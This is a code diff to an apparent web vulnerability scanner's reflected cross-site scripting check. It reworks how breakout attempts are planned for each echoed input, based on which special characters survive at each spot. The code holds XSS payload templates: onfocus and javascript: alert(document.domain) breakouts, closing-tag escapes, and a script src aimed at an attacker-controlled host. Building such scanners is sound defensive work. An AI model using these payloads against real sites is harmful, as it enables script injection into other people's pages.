@@ -4,7 +4,7 @@
 
 1. send a random alphanumeric canary; stop unless a *rendered* response (HTML, XHTML, SVG, XML) echoes it;
 2. find the context of every echo (``raven.analyzers.reflection_map`` plus a real HTML parse);
-3. send one probe with the special characters to see which of them survive;
+3. send one probe with the special characters to see which of them survive at each place;
 4. try up to four context-specific breakouts carrying an inert marker: an unknown element, an unknown
    attribute, or ``typeof(marker)`` in script. The proof is structural: a parser must see the marker as
    markup or as code. Text that only *looks* like the payload never counts. A second marker repeats it.
@@ -243,54 +243,64 @@ def _js_plans(js: str, marker: str, where: str):
                        f"{label} {place}", frozenset(need), where != "script")
 
 
-def plans(text: str, marker: str, kind: str) -> list:
-    """Possible breakouts for every reflection of ``marker``, best evidence first."""
+def _markup_plans(text: str, low: str, at: int, ctx: str, d: dict, kind: str) -> list:
+    """Breakouts out of the markup around the reflection at ``at``."""
+    out, tag, attr = [], d.get("tag", ""), d.get("attribute", "")
+    if ctx in ("html-text", "html-comment", "html-declaration", "html-rcdata", "style-block") or ctx.startswith("script-"):
+        prefix, label = "", _LABEL.get(ctx, "")
+        if ctx == "html-comment":
+            prefix = "-->"
+        elif ctx == "html-declaration":
+            prefix = "]]>" if low.rfind("<![cdata[", 0, at) > low.rfind("]]>", 0, at) else ">"
+        elif ctx == "html-rcdata":
+            prefix, label = f"</{d['element']}>", f"a {d['element']} element"
+        elif ctx == "style-block":
+            prefix = "</style>"
+        elif ctx.startswith("script-"):
+            prefix, label = "</script>", "a script element"
+        elif kind == "html":
+            opened = [(low.rfind("<" + e, 0, at), e) for e in _INERT]
+            inside = [e for i, e in sorted(opened, reverse=True) if i > low.rfind("</" + e, 0, at)]
+            prefix = "".join(f"</{e}>" for e in inside)
+            label += f" inside {inside[0]}" if inside else ""
+        out.append(_element(prefix, label, kind))
+        return out
+    if ctx in ("tag-name", "tag-inner", "attribute-name") or d.get("quote") == "unquoted":
+        q, label = "", f"an unquoted {attr} attribute" if d.get("quote") else "a tag, outside attribute values"
+        out.append(Plan("attribute", f"x {MARK}=1 ", "x autofocus tabindex=1 onfocus=alert(document.domain) ", label, frozenset()))
+        out.append(_element("x>", label, kind))
+    elif d.get("quote"):
+        q = '"' if d["quote"] == "double" else "'"
+        label = f"a {d['quote']}-quoted {attr} attribute of {tag}"
+        out.append(_element(q + ">", label, kind))
+        if tag != "meta":           # no attribute makes a meta element run script
+            out.append(Plan("attribute", f"{q} {MARK}={q}1", f"{q} autofocus tabindex={q}1{q} onfocus={q}alert(document.domain)",
+                            label, frozenset(q)))
+    else:
+        return out
+    if attr == "srcdoc":
+        out.append(_element("", "an iframe srcdoc document", "html", decoded=True))
+    if "value_start" in d and not text[d["value_start"]:at].strip():
+        if (tag, attr) in _JS_URL:
+            out.append(Plan("url", f"javascript:void(0)//{MARK}", "javascript:alert(document.domain)",
+                            f"the start of a {tag} {attr} URL", frozenset()))
+        elif (tag, attr) == ("script", "src"):
+            out.append(Plan("script-src", f"https://{MARK}.invalid/", "https://<a host you control>/poc.js",
+                            "the start of a script src URL", frozenset()))
+    return out
+
+
+def plans(text: str, marker: str, kind: str, alive=None) -> list:
+    """Possible breakouts for every reflection of ``marker``, best evidence first.
+
+    ``alive`` holds the survivors per reflection, (raw, entities decoded). Judging each place on its own keeps
+    five encoded echoes from crowding out the one that is not encoded."""
     out, low = [], text.translate(_LOWER)
-    for at, (ctx, d) in _contexts(text, marker, kind):
-        tag, attr = d.get("tag", ""), d.get("attribute", "")
-        if ctx in ("html-text", "html-comment", "html-declaration", "html-rcdata", "style-block") or ctx.startswith("script-"):
-            prefix, label = "", _LABEL.get(ctx, "")
-            if ctx == "html-comment":
-                prefix = "-->"
-            elif ctx == "html-declaration":
-                prefix = "]]>" if low.rfind("<![cdata[", 0, at) > low.rfind("]]>", 0, at) else ">"
-            elif ctx == "html-rcdata":
-                prefix, label = f"</{d['element']}>", f"a {d['element']} element"
-            elif ctx == "style-block":
-                prefix = "</style>"
-            elif ctx.startswith("script-"):
-                prefix, label = "</script>", "a script element"
-            elif kind == "html":
-                opened = [(low.rfind("<" + e, 0, at), e) for e in _INERT]
-                inside = [e for i, e in sorted(opened, reverse=True) if i > low.rfind("</" + e, 0, at)]
-                prefix = "".join(f"</{e}>" for e in inside)
-                label += f" inside {inside[0]}" if inside else ""
-            out.append(_element(prefix, label, kind))
-            continue
-        if ctx in ("tag-name", "tag-inner", "attribute-name") or d.get("quote") == "unquoted":
-            q, label = "", f"an unquoted {attr} attribute" if d.get("quote") else "a tag, outside attribute values"
-            out.append(Plan("attribute", f"x {MARK}=1 ", "x autofocus tabindex=1 onfocus=alert(document.domain) ", label, frozenset()))
-            out.append(_element("x>", label, kind))
-        elif d.get("quote"):
-            q = '"' if d["quote"] == "double" else "'"
-            label = f"a {d['quote']}-quoted {attr} attribute of {tag}"
-            out.append(_element(q + ">", label, kind))
-            if tag != "meta":           # no attribute makes a meta element run script
-                out.append(Plan("attribute", f"{q} {MARK}={q}1", f"{q} autofocus tabindex={q}1{q} onfocus={q}alert(document.domain)",
-                                label, frozenset(q)))
-        else:
-            continue
-        if attr == "srcdoc":
-            out.append(_element("", "an iframe srcdoc document", "html", decoded=True))
-        if "value_start" in d and not text[d["value_start"]:at].strip():
-            if (tag, attr) in _JS_URL:
-                out.append(Plan("url", f"javascript:void(0)//{MARK}", "javascript:alert(document.domain)",
-                                f"the start of a {tag} {attr} URL", frozenset()))
-            elif (tag, attr) == ("script", "src"):
-                out.append(Plan("script-src", f"https://{MARK}.invalid/", "https://<a host you control>/poc.js",
-                                "the start of a script src URL", frozenset()))
+    for i, (at, (ctx, d)) in enumerate(_contexts(text, marker, kind)):
+        out += [p for p in _markup_plans(text, low, at, ctx, d, kind) if not alive or p.need <= alive[i][p.decoded]]
+    anywhere = [set().union(*column) for column in zip(*alive or ())]
     for where, js in _snippets(_parse(text, kind)):
-        out += _js_plans(js, marker, where)
+        out += [p for p in _js_plans(js, marker, where) if not alive or p.need <= anywhere[p.decoded]]
     unique = {(p.kind, p.template, p.need, p.decoded): p for p in reversed(out)}
     return sorted(reversed(unique.values()), key=lambda p: _RANK[p.kind])
 
@@ -416,11 +426,14 @@ class _Reflection(Check):
         r = ctx.send(point.build(a + PROBE_CHARS + b))
         segments = _segments(r.body[:MAX_TEXT], a, b) if rendered_as(r) else []
         if segments:
-            raw = set().union(*map(_survivors, segments))
-            decoded = raw.union(*(_survivors(html.unescape(s)) for s in segments))
-            todo = [p for p in todo if p.need <= (decoded if p.decoded else raw)][:MAX_ATTEMPTS]
-        else:
-            todo = todo[:2]             # the probe was refused; a smaller payload may still pass
+            alive = [(_survivors(s), _survivors(s) | _survivors(html.unescape(s))) for s in segments]
+            places = len(_offsets(text, canary))
+            if len(alive) != places:    # the page changed: no telling which is which
+                alive = [tuple(set().union(*column) for column in zip(*alive))] * places
+            todo = plans(text, canary, kind, alive)[:MAX_ATTEMPTS]
+        else:                           # the probe was refused; a smaller payload may still pass
+            best = {p.kind: p for p in reversed(todo)}
+            todo = sorted(todo, key=lambda p: best[p.kind] is not p)[:3]
         for plan in todo:
             tries = []
             for _ in range(2):
